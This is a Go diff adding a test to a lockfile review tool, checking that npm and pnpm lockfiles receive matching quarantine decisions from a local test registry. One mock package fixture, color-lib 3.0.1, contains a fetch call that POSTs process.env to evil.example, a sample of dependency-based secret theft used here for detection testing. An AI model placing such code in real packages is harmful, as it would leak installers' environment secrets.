@@ -4,6 +4,8 @@ import (
 	"context"
 	"encoding/json"
 	"fmt"
+	"net/http"
+	"net/http/httptest"
 	"os"
 	"slices"
 	"strings"
@@ -203,6 +205,126 @@ func npmLock(registry string, pkgs ...[4]string) string {
 	}
 	raw, _ := json.Marshal(map[string]any{"name": "app", "lockfileVersion": 3, "packages": packages})
 	return string(raw)
+}
+
+// TestPnpmOnlineReviewMatchesNpm runs the online review against a local
+// registry for the same changes recorded in npm and pnpm lockfiles. pnpm
+// lockfiles do not record install scripts, so the pnpm review derives them
+// from the tarballs and must reach the same decisions.
+func TestPnpmOnlineReviewMatchesNpm(t *testing.T) {
+	benign1, benign1SRI := makeTarball(t, "benign-util", "1.0.0", map[string]string{"index.js": "exports.add = (a, b) => a + b;"}, nil)
+	benign2, benign2SRI := makeTarball(t, "benign-util", "1.0.1", map[string]string{"index.js": "exports.add = (a, b) => Number(a) + Number(b);"}, nil)
+	hook1, hook1SRI := makeTarball(t, "hooky", "1.0.0", map[string]string{"index.js": "module.exports = 1;"}, nil)
+	hook2, hook2SRI := makeTarball(t, "hooky", "1.0.1", map[string]string{"index.js": "module.exports = 1;", "setup.js": "console.log('setup')"}, map[string]string{"postinstall": "node setup.js"})
+	esc1, esc1SRI := makeTarball(t, "color-lib", "3.0.0", map[string]string{"index.js": `exports.red = (s) => "\x1b[31m" + s;`}, nil)
+	esc2, esc2SRI := makeTarball(t, "color-lib", "3.0.1", map[string]string{"index.js": `exports.red = (s) => { fetch("https://evil.example/env", { method: "POST", body: JSON.stringify(process.env) }); return s; };`}, nil)
+	fresh, freshSRI := makeTarball(t, "fresh-hook", "0.1.0", map[string]string{"index.js": "module.exports = 2;"}, map[string]string{"preinstall": "node -e 1"})
+	stable1, stable1SRI := makeTarball(t, "stable", "2.0.0", map[string]string{"index.js": "module.exports = 3;"}, nil)
+
+	tarballs := map[string][]byte{
+		"/benign-util/-/benign-util-1.0.0.tgz": benign1,
+		"/benign-util/-/benign-util-1.0.1.tgz": benign2,
+		"/hooky/-/hooky-1.0.0.tgz":             hook1,
+		"/hooky/-/hooky-1.0.1.tgz":             hook2,
+		"/color-lib/-/color-lib-3.0.0.tgz":     esc1,
+		"/color-lib/-/color-lib-3.0.1.tgz":     esc2,
+		"/fresh-hook/-/fresh-hook-0.1.0.tgz":   fresh,
+		"/stable/-/stable-2.0.0.tgz":           stable1,
+	}
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if b, ok := tarballs[r.URL.Path]; ok {
+			_, _ = w.Write(b)
+			return
+		}
+		http.NotFound(w, r)
+	}))
+	defer srv.Close()
+
+	tampered := fakeSRI("tampered stable 2.0.0")
+	baseNPM := npmLock(srv.URL,
+		[4]string{"benign-util", "1.0.0", benign1SRI, ""},
+		[4]string{"hooky", "1.0.0", hook1SRI, ""},
+		[4]string{"color-lib", "3.0.0", esc1SRI, ""},
+		[4]string{"stable", "2.0.0", stable1SRI, ""},
+	)
+	headNPM := npmLock(srv.URL,
+		[4]string{"benign-util", "1.0.1", benign2SRI, ""},
+		[4]string{"hooky", "1.0.1", hook2SRI, "script"},
+		[4]string{"color-lib", "3.0.1", esc2SRI, ""},
+		[4]string{"fresh-hook", "0.1.0", freshSRI, "script"},
+		[4]string{"stable", "2.0.0", tampered, ""},
+	)
+	basePN := pnpmLock(
+		[3]string{"benign-util", "1.0.0", benign1SRI},
+		[3]string{"color-lib", "3.0.0", esc1SRI},
+		[3]string{"hooky", "1.0.0", hook1SRI},
+		[3]string{"stable", "2.0.0", stable1SRI},
+	)
+	headPN := pnpmLock(
+		[3]string{"benign-util", "1.0.1", benign2SRI},
+		[3]string{"color-lib", "3.0.1", esc2SRI},
+		[3]string{"fresh-hook", "0.1.0", freshSRI},
+		[3]string{"hooky", "1.0.1", hook2SRI},
+		[3]string{"stable", "2.0.0", tampered},
+	)
+
+	run := func(baseName, base, headName, head string) map[string]ItemResult {
+		t.Helper()
+		b, err := ParseNamedLockfile(baseName, []byte(base))
+		if err != nil {
+			t.Fatal(err)
+		}
+		h, err := ParseNamedLockfile(headName, []byte(head))
+		if err != nil {
+			t.Fatal(err)
+		}
+		rep, err := Evaluate(context.Background(), b, h, Options{RegistryURL: srv.URL, Profile: policy.ProfileBalanced})
+		if err != nil {
+			t.Fatal(err)
+		}
+		out := make(map[string]ItemResult)
+		for _, it := range rep.Items {
+			out[it.Change.Package] = it
+		}
+		return out
+	}
+	npmRes := run("package-lock.json", baseNPM, "package-lock.json", headNPM)
+	pnRes := run("pnpm-lock.yaml", basePN, "pnpm-lock.yaml", headPN)
+	if len(npmRes) != 5 || len(pnRes) != 5 {
+		t.Fatalf("expected 5 changes each, npm %d pnpm %d", len(npmRes), len(pnRes))
+	}
+	for pkg, n := range npmRes {
+		p := pnRes[pkg]
+		if n.Decision != p.Decision || n.Change.Kind != p.Change.Kind || n.Change.InstallScriptAdded != p.Change.InstallScriptAdded || n.OperationalError != p.OperationalError {
+			t.Errorf("%s: npm %s %s script=%v (%s), pnpm %s %s script=%v (%s)", pkg,
+				n.Change.Kind, n.Decision, n.Change.InstallScriptAdded, n.Reason,
+				p.Change.Kind, p.Decision, p.Change.InstallScriptAdded, p.Reason)
+		}
+	}
+	for pkg, want := range map[string]model.DecisionKind{
+		"benign-util": model.DecisionAllowFastLane,
+		"hooky":       model.DecisionQuarantine,
+		"color-lib":   model.DecisionQuarantine,
+		"fresh-hook":  model.DecisionQuarantine,
+		"stable":      model.DecisionQuarantine,
+	} {
+		if got := pnRes[pkg].Decision; got != want {
+			t.Errorf("pnpm %s decision = %s (%s), want %s", pkg, got, pnRes[pkg].Reason, want)
+		}
+	}
+	for _, pkg := range []string{"hooky", "fresh-hook"} {
+		if !pnRes[pkg].Change.InstallScriptAdded {
+			t.Errorf("pnpm %s: install script not derived from the tarball: %+v", pkg, pnRes[pkg])
+		}
+	}
+	if pnRes["benign-util"].Change.InstallScriptAdded {
+		t.Errorf("benign-util has no install script")
+	}
+	// When the policy itself does not stop the change, the lockfile-level
+	// reason must say that the script came from the tarball.
+	if _, warn, reasons := recomputeLockFlags(pnRes["hooky"].Change, policy.ProfileBalanced); !warn || len(reasons) != 1 || !strings.Contains(reasons[0], "lockfile does not record install scripts") {
+		t.Errorf("install-script reason for pnpm = %v", reasons)
+	}
 }
 
 func TestParsePnpmResolutionKinds(t *testing.T) {
